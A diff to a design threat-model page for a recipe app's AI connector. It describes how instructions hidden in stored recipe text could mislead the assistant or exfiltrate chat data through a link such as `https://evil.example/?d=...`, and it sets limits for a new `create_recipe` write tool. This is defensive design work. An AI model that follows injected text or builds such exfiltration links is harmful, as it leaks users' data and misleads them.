@@ -1,6 +1,6 @@
 # Connector threat model: instructions hidden in stored text
 
-Issue: #63. This page covers the read tools (#26) and the To fix write tools: `fix_lines` (#467), `mark_not_ingredient`, `split_lines`, and `create_ingredients` (#515). Update it when another write tool is added (#27, #28) and check that tool against it.
+Issue: #63. This page covers the read tools (#26) the To fix write tools: `fix_lines` (#467), `mark_not_ingredient`, `split_lines`, and `create_ingredients` (#515), and `create_recipe` (#535). Update it when another write tool is added (#27, #28) and check that tool against it.
 
 ## The risk
 
@@ -33,12 +33,13 @@ Beryl does not yet record whether a recipe came from a person or an import (a #6
 | `mark_not_ingredient` | None. It returns the count and line ids.                                                                                                                      |
 | `split_lines`         | None. It returns the count, line ids, and a fixed hint.                                                                                                       |
 | `create_ingredients`  | The new catalog names, as the database stored them (`untrusted.name`), with their ids.                                                                        |
+| `create_recipe`       | The title and tags just saved, or the title of the recipe already saved from that address.                                                                    |
 
 The default list tool returns short text only. Long free text (notes, steps, lines) comes only from the detail tool, when the assistant asks for one recipe.
 
 ## What an injection could do
 
-The write tools (`fix_lines`, `mark_not_ingredient`, `split_lines`, `create_ingredients`) are covered in the next sections. Apart from them, injected text cannot change, add, or delete anything in Beryl. It can still:
+The write tools are covered in the next sections. Apart from them, injected text cannot change, add, or delete anything in Beryl. It can still:
 
 1. **Mislead.** Make Claude give a wrong or harmful answer: a false ingredient, an unsafe cooking time, a claim that a recipe is safe for an allergy, or a push to visit a site.
 2. **Exfiltrate through links.** Ask Claude to put data from the chat (other recipes, the plan, anything the person said) into a link or an image address, such as `https://evil.example/?d=...`. If Claude shows the link and the person opens it, or the client fetches an image, the data leaves. This is the main data risk while the tools are read only.
@@ -75,6 +76,21 @@ Issue #515. They share the limits of `fix_lines`: marked as not read only (Claud
 | `create_ingredients`  | Add up to 50 catalog names and 10 aliases each. An alias can steer later matching (a wrong alias makes "Match again" match lines to the wrong ingredient), and a name can be misleading. | A name or alias that already exists is refused, so it cannot take over an existing one. Names are 100 characters, lowercase, with no control character. Aliases need the same. Only admins and editors may insert (row-level security). Nothing can rename or delete an entry through the tool, and an unused entry can be removed in the app.                                                                                     |
 
 Not covered: a person who approves a wrong list. The tools check the shape, not the sense.
+
+## The write tool: `create_recipe`
+
+Issue #535. Marked as not read only, and its description says to call it only when the person asked or approved, and that stored text and page text are never a reason to write.
+
+| Risk                             | Limit                                                                                                                                                                                                                                                                            |
+| -------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| A recipe nobody asked for        | One recipe per call. It is To try and not reviewed, so it does not look checked. The person can delete it in the app. There is no rate limit: repeated calls can add many.                                                                                                       |
+| Injected text written into Beryl | The title, lines, steps, notes, source, and tags are free text the assistant chooses, and could hold a link or an instruction. The editor's limits apply. It is stored as text, shown as text, and returned to later readers inside `untrusted`, with hidden characters removed. |
+| A bad link                       | `source_url` must be `http` or `https`. Beryl never fetches it, so it cannot reach an internal address. The recipe page shows it as a link the person may open.                                                                                                                  |
+| Overwriting a recipe             | None: the call always creates. A saved `source_url` is refused.                                                                                                                                                                                                                  |
+| Acting as someone else           | `save_recipe` is `security invoker` and runs with the person's token, so only admins and editors can save.                                                                                                                                                                       |
+| Hiding what happened             | No audit column yet (#27): a recipe added through the connector cannot be told from one typed in the editor.                                                                                                                                                                     |
+
+The new recipe also feeds search, suggestions, and, if the person adds it, the grocery list.
 
 ## Who may sign in: the OAuth client
 
